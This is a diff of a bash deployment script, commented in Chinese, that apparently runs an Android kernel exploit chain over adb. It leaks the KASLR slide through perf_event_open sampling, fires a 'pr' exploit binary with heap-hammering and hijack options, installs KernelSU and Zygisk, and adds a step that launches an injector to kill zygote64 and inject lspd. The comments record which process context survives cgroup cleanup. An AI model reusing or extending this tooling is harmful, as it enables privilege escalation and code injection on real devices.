@@ -1,8 +1,11 @@
 #!/usr/bin/env bash
-# deploy/02-stage-a.sh —— 段 A：采样 → 求 KASLR slide → 打靶 → KSU → zygiskd → injector → kill zygote
+# deploy/02-stage-a.sh —— 段 A：采样 → 求 KASLR slide → 打靶 → KSU → 装模块 → zygiskd → 等 daemon detach
 #
-# 这一段跑完 App 会退出、system_server 会重启几次，属正常。
-# 结束时 post.sh 会写 POST-A DONE；injector 随后独立跑（等 60s → 起 lspd → 注入）。
+# ★ injector 由本脚本（shell 域）启动，不由 post.sh 启动：
+#   post.sh 跑在 KID（uid 0）里，它起的子进程会在 kill zygote 时被 cgroup 清理连带杀掉。
+#   shell 域的进程不受影响（docs/07 实测）。
+#
+# 这一段跑完 framework 会软重启几次、adb 可能短暂掉线，属正常。
 source "$(dirname "${BASH_SOURCE[0]}")/lib.sh"
 
 EXPECT_KERNEL="${EXPECT_KERNEL:-5.4.281-qgki-g00caa393cdd5}"
@@ -46,7 +49,7 @@ say "采样行数=${lines:-0}"
 [ "${lines:-0}" -gt 1000 ] || die "采样太少（$DEV_TMP/ips.txt），perf_event_open 可能被拦"
 
 say "拉到本地 $WORK_DIR/ips.txt"
-a pull "$DEV_TMP/ips.txt" "$WORK_DIR/ips.txt" >/dev/null || die "pull ips.txt 失败"
+a pull "$DEV_TMP/ips.txt" "$(winpath "$WORK_DIR/ips.txt")" >/dev/null || die "pull ips.txt 失败"
 
 # ---------- 2. 求 slide ----------
 hr
@@ -54,13 +57,15 @@ say "[2/4] 抽样 + 求 KASLR slide"
 # 与 App 端一致：每 8 行取 1 行、最多 15000 样本
 awk 'NR%8==0' "$WORK_DIR/ips.txt" | head -15000 > "$WORK_DIR/sample.txt"
 PY=""
-for c in python3 python py; do
+# 注意顺序：WindowsApps 里的 python3 是 Microsoft Store stub，会静默失败，所以真实 python 优先
+for c in python python3 py; do
   if command -v "$c" >/dev/null 2>&1; then PY="$c"; break; fi
 done
 [ -n "$PY" ] || die "找不到 python（需要 python3）"
 
 slide_rc=0
-slide_out=$("$PY" "$DEPLOY_DIR/slide.py" "$WORK_DIR/sample.txt" --ctrl "$ASSET_DIR/ctrl.txt") || slide_rc=$?
+# 注意：python 是 Windows 原生程序，不认 MSYS 的 /d/... 路径，必须 winpath
+slide_out=$("$PY" "$(winpath "$DEPLOY_DIR/slide.py")" "$(winpath "$WORK_DIR/sample.txt")" --ctrl "$(winpath "$ASSET_DIR/ctrl.txt")") || slide_rc=$?
 printf '%s\n' "$slide_out" | sed 's/^/  /'
 [ "$slide_rc" -eq 0 ] || die "求 slide 失败（NOSLIDE 就是证据不足，不要猜；换一次开机重来）"
 SLIDE=$(printf '%s\n' "$slide_out" | awk '/^SLIDE /{print $2}')
@@ -71,7 +76,8 @@ say "SLIDE = $SLIDE"
 hr
 say "[3/4] 打靶（后台跑，随后轮询 post_prod2.out）"
 say "  提示：打靶成功会触发 framework 软重启，adb 可能短暂掉线 30–60s，属正常"
-ash "rm -f $DEV_TMP/post_prod2.out $DEV_TMP/inject_result.txt $DEV_TMP/pr.log"
+# 保留 pr.log（跨 boot 的历史证据），只清本轮的 post 产物与 marker
+ash "rm -f $DEV_TMP/post_prod2.out $DEV_TMP/inject_result.txt $DEV_TMP/post_started $DEV_TMP/tick.log; cp -f $DEV_TMP/pr.log $DEV_TMP/pr.log.prev 2>/dev/null; true"
 
 PRCMD="nohup setsid $DEV_TMP/pr $SLIDE hammer hijack shape2 sen victim shell ph2=0 ncopy5 shots=25 maxr=8 nph=7 rounds=200 wcpu=6 mcpu=0 kids post=$DEV_TMP/post.sh > $DEV_TMP/pr.log 2>&1 < /dev/null &"
 ash "$PRCMD"
@@ -105,9 +111,21 @@ hr
 if [ "$done_flag" -eq 1 ]; then
   say "段 A 完成（POST-A DONE）"
   if ash "grep -q 'READY_FOR_B=1' $DEV_TMP/post_prod2.out 2>/dev/null"; then
-    say "READY_FOR_B=1 ⇒ 可进段 B（injector 会在 60s 后自己起 lspd 并注入）"
+    say "READY_FOR_B=1 ⇒ zn-daemon 已 detach，可以 kill zygote 了"
+  else
+    say "⚠ 没看到 READY_FOR_B=1，仍尝试启动 injector（失败看 post_prod2.out 的 zn_daemon_ppid）"
   fi
-  say "下一步：bash deploy/03-stage-b.sh（约 2 分钟后跑，它会自己等）"
+
+  # ★ 关键：injector 必须由 shell 域（uid 2000）启动。
+  # 它负责 kill zygote64，而 kill zygote 会触发 libprocessgroup 清理 uid 0 / uid 1000x 的 cgroup；
+  # 只有 shell 的 cgroup 不受影响。旧版由 post.sh（KID, uid 0）启动的 injector 会被当场带走，
+  # 实测 dmesg：libprocessgroup: Successfully killed process cgroup uid 0 pid 19446。
+  say "启动 injector（shell 域，setsid 脱离）"
+  ash "rm -f $DEV_TMP/injector.out; nohup setsid sh $DEV_TMP/injector.sh > $DEV_TMP/injector.out 2>&1 < /dev/null & echo started"
+  sleep 3
+  say "injector 进程数=$(ash "ps -A | grep -c '[i]njector.sh'" | tr -d '\r')"
+  say "它会：kill zygote → 等 nsdaemon → 起 lspd → 等 specialize，全程约 1–2 分钟"
+  say "下一步：bash deploy/03-stage-b.sh（它会自己等 inject_result.txt）"
 else
   die "超时没等到 POST-A DONE；看上面 post_prod2.out / pr.log 尾部定位"
 fi
